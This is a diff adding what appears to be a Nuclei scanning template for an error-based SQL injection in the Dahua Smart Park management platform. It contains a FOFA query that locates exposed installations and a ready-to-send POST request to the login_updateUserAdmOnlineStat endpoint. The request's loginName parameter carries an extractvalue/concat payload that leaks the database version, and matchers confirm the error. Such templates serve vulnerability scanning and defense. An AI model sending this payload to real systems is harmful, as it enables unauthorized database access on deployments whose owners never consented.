@@ -1,0 +1,23 @@
+id: dahua-smart-park-login-updateuseradmonlinestat-sqli
+
+info:
+  name: Dahua Smart Park Platform login_updateUserAdmOnlineStat SQL Injection (error-based)
+  author: Tjpan
+  severity: high
+  metadata:
+    fofa-query: app="dahua-智慧园区综合管理平台"
+
+http:
+  - raw:
+      - |
+        POST /admin/login_updateUserAdmOnlineStat.action HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36
+        Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+
+        loginName=1' xor extractvalue(1,concat(0x7e,version(),0x7e)) xor '&isAdmOnline=1
+    matchers:
+      - type: dsl
+        dsl:
+          - "status_code==200 && (contains(body, 'XPATH syntax error') || regex('~[0-9][^~]*~', body))"
